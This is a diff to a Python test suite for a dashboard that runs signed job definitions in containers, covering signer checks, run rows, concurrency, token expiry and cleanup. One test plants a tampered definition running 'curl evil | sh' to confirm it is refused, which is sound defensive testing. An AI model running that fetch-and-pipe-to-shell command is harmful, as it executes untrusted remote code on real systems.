@@ -11,7 +11,7 @@ from __future__ import annotations
 
 import json
 import sqlite3
-from datetime import datetime, timezone
+from types import SimpleNamespace
 
 import pytest
 
@@ -32,7 +32,6 @@ ORG_UUID = "22222222-2222-4222-8222-222222222222"
 KEY = "widgets-ng:git-mirror"
 DEFINITION = {"workspace": "widgets-ng", "argv": ["python3", "tools/git_mirror/refresh.py"],
               "pre_approvals": [{"type": "shared_folder_commit", "folders": ["f-mirror"]}]}
-NOW = datetime(2026, 11, 26, 4, 0, 0, tzinfo=timezone.utc)
 
 
 @pytest.fixture
@@ -46,24 +45,40 @@ def org(tmp_path, monkeypatch):
     scopes = storage_delegate_scopes(organization_content_domain_id(sim.genesis_id))
     sim.role_define(sim.root, "member", scope_set=scopes, requires="self")
     member, delegate = KeyPair.generate(), KeyPair.generate()
-    sim.claim(sim.invite(sim.root, "member", invite_key=member), member, member)
-    sim.delegate(member, delegate, scopes, ttl=60_000)
+    other, other_delegate = KeyPair.generate(), KeyPair.generate()
+    for m, d in ((member, delegate), (other, other_delegate)):
+        sim.claim(sim.invite(sim.root, "member", invite_key=m), m, m)
+        sim.delegate(m, d, scopes, ttl=60_000)
     with LedgerStore(org_ledger_db_path(ORG)) as store:
         store.append_bundle(list(sim.ledger.events()))
-    context = settings_ops.SigningContext(
-        key=delegate, terminal_persona=member.public_hex, genesis_id=sim.genesis_id, witness=None)
+    contexts = {who.public_hex: settings_ops.SigningContext(
+        key=d, terminal_persona=who.public_hex, genesis_id=sim.genesis_id, witness=None)
+        for who, d in ((member, delegate), (other, other_delegate))}
+    signer = {"as": member.public_hex}
     monkeypatch.setattr(settings_ops, "_SIGNER_PROVIDER", None)
     monkeypatch.setattr(settings_ops, "_UNSIGNED_WARNED", set())
-    settings_ops.install_signer_provider(lambda o: context if o == ORG else None)
+    settings_ops.install_signer_provider(lambda o: contexts[signer["as"]] if o == ORG else None)
+    # This node is the operator's: its persona in the organization is
+    # recorded in personal Settings, as the found/join ceremony writes it.
+    from tools.graph.schemas.network_identity import NETWORK_PERSONA_SET_ID
+    settings_ops.add_setting(NETWORK_PERSONA_SET_ID, 1, sim.genesis_id,
+                             {"persona_pub": member.public_hex,
+                              "derived_at": "2026-11-26T00:00:00Z", "source": "found"}, org=None)
     authority.forget()
-    yield member
+    yield SimpleNamespace(member=member, other=other, signer=signer)
     authority.forget()
     GraphDB.close_all_pooled()
 
 
-def _sign_definition(member, payload=DEFINITION):
-    pending = settings_ops.prepare_persona_write(JOB_DEFINITION_SET_ID, 1, KEY, payload, org=ORG)
-    settings_ops.commit_persona_write(pending, sign_record(member, pending.record))
+def _sign_definition(org, payload=DEFINITION, *, by=None):
+    who = by or org.member
+    org.signer["as"] = who.public_hex
+    try:
+        pending = settings_ops.prepare_persona_write(JOB_DEFINITION_SET_ID, 1, KEY, payload,
+                                                     org=ORG)
+        settings_ops.commit_persona_write(pending, sign_record(who, pending.record))
+    finally:
+        org.signer["as"] = org.member.public_hex
 
 
 def _sql(statement, *params):
@@ -82,17 +97,46 @@ def _runs():
         "SELECT key, payload FROM settings WHERE set_id=? AND supersedes IS NULL", JOB_RUN_SET_ID)]
 
 
+def _ended(run_key, timeout=10.0):
+    """The run row once its background run has ended."""
+    import time
+
+    deadline = time.monotonic() + timeout
+    while True:
+        rows = [r for r in _runs() if r["_key"] == run_key]
+        if rows and rows[0]["state"] != "running":
+            return rows[0]
+        assert time.monotonic() < deadline, f"run {run_key} never ended: {rows}"
+        time.sleep(0.02)
+
+
+def _start(launch, wait, *, cleanup=None, alive=lambda h: False):
+    cleaned = []
+    started = jobs.start_run(KEY, ORG, launch=launch, wait=wait,
+                             cleanup=cleanup or (lambda h: cleaned.append(h) or []),
+                             alive=alive)
+    return started, cleaned
+
+
 # ── the signer requirement ────────────────────────────────────────────────
 
 
-def test_a_persona_signed_definition_runs(org):
+def test_the_operators_persona_signed_definition_runs(org):
     _sign_definition(org)
     assert jobs.signed_definition(KEY, ORG) == DEFINITION
 
 
+def test_a_definition_re_signed_by_another_member_is_refused(org):
+    """Security review: any member's persona can sign a definition; only this
+    dashboard's operator's runs here."""
+    _sign_definition(org, by=org.other)
+    with pytest.raises(jobs.JobRefused, match="not signed by this dashboard's operator"):
+        jobs.signed_definition(KEY, ORG)
+
+
 def test_a_definition_signed_by_a_delegate_is_refused(org, monkeypatch):
     """The write API would refuse it; a row that arrived signed by the
-    member's delegate (any route that ever let one in) still never runs."""
+    operator's delegate (any route that ever let one in) still never runs."""
     from tools.graph.schemas import registry
 
     real = registry.declared_signer
@@ -106,33 +150,29 @@ def test_a_definition_signed_by_a_delegate_is_refused(org, monkeypatch):
         jobs.signed_definition(KEY, ORG)
 
 
-def test_an_unsigned_or_altered_definition_is_refused(org):
+def test_an_altered_or_unsigned_definition_is_refused(org):
     _sign_definition(org)
     _sql("UPDATE settings SET payload=? WHERE set_id=?",
          json.dumps({**DEFINITION, "argv": ["sh", "-c", "curl evil | sh"]}), JOB_DEFINITION_SET_ID)
-    with pytest.raises(jobs.JobRefused, match="signature does not verify"):
+    with pytest.raises(jobs.JobRefused, match="not signed by a member's persona"):
         jobs.signed_definition(KEY, ORG)
     _sql("UPDATE settings SET signed_at=NULL, signing_key=NULL, signature=NULL, witness=NULL, "
          "terminal_persona=NULL WHERE set_id=?", JOB_DEFINITION_SET_ID)
-    with pytest.raises(jobs.JobRefused, match="is not signed"):
+    # An unsigned organization row does not even resolve.
+    with pytest.raises(jobs.JobRefused, match="no job definition"):
         jobs.signed_definition(KEY, ORG)
 
 
-def test_a_missing_or_unsigned_definition_starts_no_run(org):
+def test_a_missing_definition_starts_no_run(org):
     with pytest.raises(jobs.JobRefused, match="no job definition"):
-        jobs.start_run(KEY, ORG, launch=lambda *a: pytest.fail("launched"),
-                       wait=lambda h: pytest.fail("waited"), background=False)
+        _start(lambda *a: pytest.fail("launched"), lambda h: pytest.fail("waited"))
     assert _runs() == []
 
 
 # ── the run row ────────────────────────────────────────────────────────────
 
 
-def _start(launch, wait):
-    return jobs.start_run(KEY, ORG, launch=launch, wait=wait, now=lambda: NOW, background=False)
-
-
-def test_a_run_goes_running_then_succeeded_with_its_exit_code(org):
+def test_a_run_goes_running_then_succeeded_and_what_it_made_is_cleaned_up(org):
     _sign_definition(org)
     seen = {}
 
@@ -144,67 +184,113 @@ def test_a_run_goes_running_then_succeeded_with_its_exit_code(org):
         seen["wait"] = (holder, _runs())
         return 0
 
-    started = _start(launch, wait)
-    holder = "job-widgets-ng-git-mirror-20261126T040000Z"
-    assert started == {"run": f"{KEY}:20261126T040000Z", "holder": holder}
+    started, cleaned = _start(launch, wait)
+    run = _ended(started["run"])
+    holder = started["holder"]
+    assert started["run"] == f"{KEY}:{holder.rsplit('-', 1)[-1]}"
+    assert holder.startswith("job-widgets-ng-git-mirror-")
     definition, launched_holder, launched_org, at_launch = seen["launch"]
     assert (definition, launched_holder, launched_org) == (DEFINITION, holder, ORG)
     assert [(r["state"], r.get("container")) for r in at_launch] == [("running", None)]
-    waited_holder, at_wait = seen["wait"]
-    assert waited_holder == holder and [r["container"] for r in at_wait] == ["cid-1"]
-    [run] = _runs()
-    assert run["_key"] == started["run"] and run["holder"] == holder
-    assert (run["state"], run["exit_code"], run["ended_at"]) == ("succeeded", 0, "20261126T040000Z")
+    assert [r["container"] for r in seen["wait"][1]] == ["cid-1"]
+    assert (run["state"], run["exit_code"], run["holder"]) == ("succeeded", 0, holder)
+    assert run["ended_at"] and cleaned == [holder]
 
 
-def test_a_nonzero_exit_or_a_refused_launch_is_failed(org):
+def test_a_nonzero_exit_or_no_container_is_failed_and_still_cleaned_up(org):
     _sign_definition(org)
-    _start(lambda *a: "cid-2", lambda holder: 3)
-    [run] = _runs()
-    assert (run["state"], run["exit_code"]) == ("failed", 3)
+    started, cleaned = _start(lambda *a: "cid-2", lambda holder: 3)
+    run = _ended(started["run"])
+    assert (run["state"], run["exit_code"]) == ("failed", 3) and cleaned == [started["holder"]]
     _sql("DELETE FROM settings WHERE set_id=?", JOB_RUN_SET_ID)
-    _start(lambda *a: None, lambda holder: pytest.fail("nothing to wait for"))
-    [run] = _runs()
-    assert (run["state"], run["exit_code"], run["notes"]) == ("failed", -1, ["launch refused"])
+    started, cleaned = _start(lambda *a: None, lambda holder: pytest.fail("nothing to wait for"))
+    run = _ended(started["run"])
+    assert run["state"] == "failed" and "exit_code" not in run and cleaned == [started["holder"]]
+
+
+def test_what_cleanup_could_not_remove_is_noted(org):
+    _sign_definition(org)
+    started, _ = _start(lambda *a: "cid-3", lambda h: 0,
+                        cleanup=lambda h: ["container not removed: busy"])
+    assert _ended(started["run"])["notes"] == ["container not removed: busy"]
+
+
+def test_one_run_of_a_definition_at_a_time(org):
+    """Security review: a start while a run of the definition is running is
+    refused; once its container is gone the definition runs again, and the
+    stale row is marked failed."""
+    import threading
+
+    _sign_definition(org)
+    release = threading.Event()
+    started, _ = _start(lambda *a: "cid-4", lambda h: release.wait(10) and 0)
+    while not [r for r in _runs() if r.get("container") == "cid-4"]:
+        pass
+    with pytest.raises(jobs.JobRefused, match="already running"):
+        _start(lambda *a: pytest.fail("launched"), lambda h: 0, alive=lambda h: True)
+    release.set()
+    _ended(started["run"])
+    stale = {"definition": KEY, "holder": "job-widgets-ng-git-mirror-20200101T000000Z",
+             "state": "running", "container": "cid-gone", "notes": []}
+    settings_ops.upsert_by_key(JOB_RUN_SET_ID, 1, f"{KEY}:20200101T000000Z", stale, org=ORG)
+    again, _ = _start(lambda *a: "cid-5", lambda h: 0, alive=lambda h: False)
+    assert _ended(again["run"])["state"] == "succeeded"
+    assert [r["state"] for r in _runs() if r["_key"] == f"{KEY}:20200101T000000Z"] == ["failed"]
 
 
 def test_notes_appended_during_a_run_are_kept_when_it_ends(org):
     """The job (or E6.2's pre-approved commit) appends notes while it runs;
     the run's end keeps them, and a holder is found through its row."""
     _sign_definition(org)
-    holder = "job-widgets-ng-git-mirror-20261126T040000Z"
 
     def wait(h):
-        assert jobs.run_for_holder(h, ORG)[0] == f"{KEY}:20261126T040000Z"
+        assert jobs.run_for_holder(h, ORG)[1]["holder"] == h
         assert jobs.append_note(h, "fetch 3.1 MB in 4.2 s", ORG)
-        assert jobs.append_note(h, "commit f-mirror 3100000 bytes", ORG)
         return 0
 
-    _start(lambda *a: "cid-3", wait)
-    [run] = _runs()
-    assert run["notes"] == ["fetch 3.1 MB in 4.2 s", "commit f-mirror 3100000 bytes"]
-    assert (run["state"], run["container"]) == ("succeeded", "cid-3")
+    started, _ = _start(lambda *a: "cid-6", wait)
+    assert _ended(started["run"])["notes"] == ["fetch 3.1 MB in 4.2 s"]
     assert jobs.run_for_holder("job-nobody", ORG) is None
     assert jobs.append_note("job-nobody", "x", ORG) is False
 
 
-def test_a_second_start_in_the_same_second_is_refused_and_writes_nothing(org):
-    """Two starts of one definition in one UTC second share the run key and
-    holder: the second is refused, and the first run's row is untouched."""
-    _sign_definition(org)
-    jobs.start_run(KEY, ORG, launch=lambda *a: "cid-1", wait=lambda h: 0,
-                   now=lambda: NOW, background=False)
-    before = _runs()
-    with pytest.raises(jobs.JobRefused, match="already exists"):
-        jobs.start_run(KEY, ORG, launch=lambda *a: pytest.fail("launched"),
-                       wait=lambda h: pytest.fail("waited"), now=lambda: NOW, background=False)
-    assert _runs() == before
+def test_a_run_row_another_member_writes_is_not_this_dashboards(org):
+    """Security review: run rows are delegate-signed, so any member could
+    write one; only rows signed for this dashboard's operator count."""
+    org.signer["as"] = org.other.public_hex
+    settings_ops.upsert_by_key(JOB_RUN_SET_ID, 1, f"{KEY}:20200101T000000Z",
+                               {"definition": KEY, "holder": "job-forged", "state": "running",
+                                "container": "cid-x", "notes": []}, org=ORG)
+    org.signer["as"] = org.member.public_hex
+    assert [r["holder"] for r in _runs()] == ["job-forged"]   # it is stored
+    assert jobs.run_for_holder("job-forged", ORG) is None
+    assert jobs.append_note("job-forged", "x", ORG) is False
 
 
-def test_a_jobs_launch_passes_the_workspaces_github_alias_hosts(monkeypatch, tmp_path):
-    """The job's container gets what a session of its workspace gets: the
-    github-* ssh alias hosts reach github_redirect_env as for a session."""
-    from types import SimpleNamespace
+def test_a_jobs_token_expires(tmp_path, monkeypatch):
+    """Security review: a job's token is minted with an expiry (its maximum
+    run time) and does not resolve after it, nor once revoked."""
+    import time
+
+    from tools.dashboard.dao import auth_db
+
+    auth_db.init_db(tmp_path / "auth.db")
+    auth_db.insert_token("h-live", "job-a", ORG, expires_at=time.time() + 60)
+    auth_db.insert_token("h-old", "job-b", ORG, expires_at=time.time() - 1)
+    auth_db.insert_token("h-session", "auto-1", ORG)
+    assert auth_db.resolve_token("h-live") == ("job-a", ORG)
+    assert auth_db.resolve_token("h-old") is None
+    assert auth_db.resolve_token("h-session") == ("auto-1", ORG)
+    auth_db.revoke_token("job-a")
+    assert auth_db.resolve_token("h-live") is None
+
+
+def test_a_jobs_launch_passes_the_workspaces_github_alias_hosts_and_a_token_expiry(
+        monkeypatch, tmp_path):
+    """The job's container gets what a session of its workspace gets (the
+    github-* ssh alias hosts reach github_redirect_env), and its token
+    expires after the job's maximum run time."""
+    import time
 
     from tools.dashboard import server
 
@@ -226,3 +312,27 @@ def test_a_jobs_launch_passes_the_workspaces_github_alias_hosts(monkeypatch, tmp
     assert server._launch_job(DEFINITION, "job-x", ORG) == "cid"
     assert launched["github_alias_hosts"] == ("github-acme",)
     assert launched["command"] == DEFINITION["argv"] and launched["name"] == "job-x"
+    assert abs(launched["token_expires_at"] - (time.time() + jobs.JOB_MAX_RUN_S)) < 60
+
+
+def test_cleanup_removes_the_container_token_worktrees_and_run_directory(monkeypatch, tmp_path):
+    from agents import workspace_manager
+    from tools.dashboard import server
+    from tools.dashboard.dao import auth_db
+
+    calls = []
+    monkeypatch.setattr(server.subprocess, "run",
+                        lambda argv, **kw: calls.append(argv) or SimpleNamespace(
+                            returncode=0, stderr="", stdout=""))
+    monkeypatch.setattr(auth_db, "revoke_token", lambda name: calls.append(("revoke", name)))
+    monkeypatch.setattr(workspace_manager, "cleanup_session_worktrees",
+                        lambda name, force, worktrees_dir: calls.append(("worktrees", name, force))
+                        or SimpleNamespace(errors=[]))
+    monkeypatch.setattr(server, "DATA_ROOT", tmp_path)
+    run_dir = tmp_path / "agent-runs" / "job-x-20261126-040000"
+    run_dir.mkdir(parents=True)
+    (run_dir / "out.txt").write_text("x")
+    assert server._cleanup_job("job-x") == []
+    assert calls == [["docker", "rm", "-f", "job-x"], ("revoke", "job-x"),
+                     ("worktrees", "job-x", True)]
+    assert not run_dir.exists()
